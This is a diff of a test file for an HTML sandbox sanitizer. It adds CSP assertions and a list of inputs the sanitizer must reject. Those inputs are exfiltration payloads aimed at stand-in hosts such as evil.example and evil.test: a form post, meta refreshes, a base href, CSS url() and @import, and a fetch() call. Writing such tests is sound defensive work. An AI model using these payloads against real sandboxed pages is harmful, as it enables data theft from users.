@@ -277,6 +277,9 @@ parent.postMessage({ type: 'snap:ready' }, '*');
     const fenced = '```html\n' + MINIMAL_VALID_HTML + '\n```';
     const prepared = prepareSandboxedGameHtml(fenced, SAMPLE_DATA_URL);
 
+    expect(SANDBOX_CSP_POLICY).toContain("form-action 'none'");
+    expect(SANDBOX_CSP_POLICY).toContain("base-uri 'none'");
+    expect(SANDBOX_CSP_POLICY).toContain("frame-src 'none'");
     expect(prepared).toContain(`<meta http-equiv="Content-Security-Policy" content="${SANDBOX_CSP_POLICY}">`);
     expect(prepared).toContain('window.SNAP_IMAGE="data:image\\u002fpng;base64,');
 
@@ -297,12 +300,19 @@ parent.postMessage({ type: 'snap:ready' }, '*');
     expect(prepared).toContain(SANDBOX_CSP_POLICY);
   });
 
-  it('rejects external script tags, external src/href URLs, CSS url(), and network APIs', () => {
+  it('rejects external script tags, form/meta-refresh/link/iframe exfiltration tags, external src/href URLs, CSS url(), and network APIs', () => {
     const forbiddenCases = [
       MINIMAL_VALID_HTML.replace('</head>', '<script src="https://cdn.example.com/lib.js"></script></head>'),
       MINIMAL_VALID_HTML.replace('</head>', '<script src="/local.js"></script></head>'),
-      MINIMAL_VALID_HTML.replace('</body>', '<img src="https://example.com/pic.png" /></body>'),
+      MINIMAL_VALID_HTML.replace('</body>', '<form action=https://evil.example method=post><input name="img"></form></body>'),
+      MINIMAL_VALID_HTML.replace('</body>', '<form><button>Submit</button></form></body>'),
+      MINIMAL_VALID_HTML.replace('</head>', '<meta http-equiv=refresh content="0;url=https://evil.example"></head>'),
+      MINIMAL_VALID_HTML.replace('</head>', '<meta http-equiv="refresh" content="1;url=https://evil.example"></head>'),
       MINIMAL_VALID_HTML.replace('</head>', '<link rel="stylesheet" href="https://fonts.googleapis.com/css2" /></head>'),
+      MINIMAL_VALID_HTML.replace('</head>', '<link rel="prefetch" href="data:text/plain,hi" /></head>'),
+      MINIMAL_VALID_HTML.replace('</body>', '<iframe srcdoc="<p>nested</p>"></iframe></body>'),
+      MINIMAL_VALID_HTML.replace('</head>', '<base href="https://evil.example/" /></head>'),
+      MINIMAL_VALID_HTML.replace('</body>', '<img src="https://example.com/pic.png" /></body>'),
       MINIMAL_VALID_HTML.replace('</head>', '<style>body{background:url("https://evil.test/bg.png")}</style></head>'),
       MINIMAL_VALID_HTML.replace('</head>', '<style>@import "https://evil.test/a.css";</style></head>'),
       MINIMAL_VALID_HTML.replace("parent.postMessage", "fetch('https://evil.test'); parent.postMessage"),
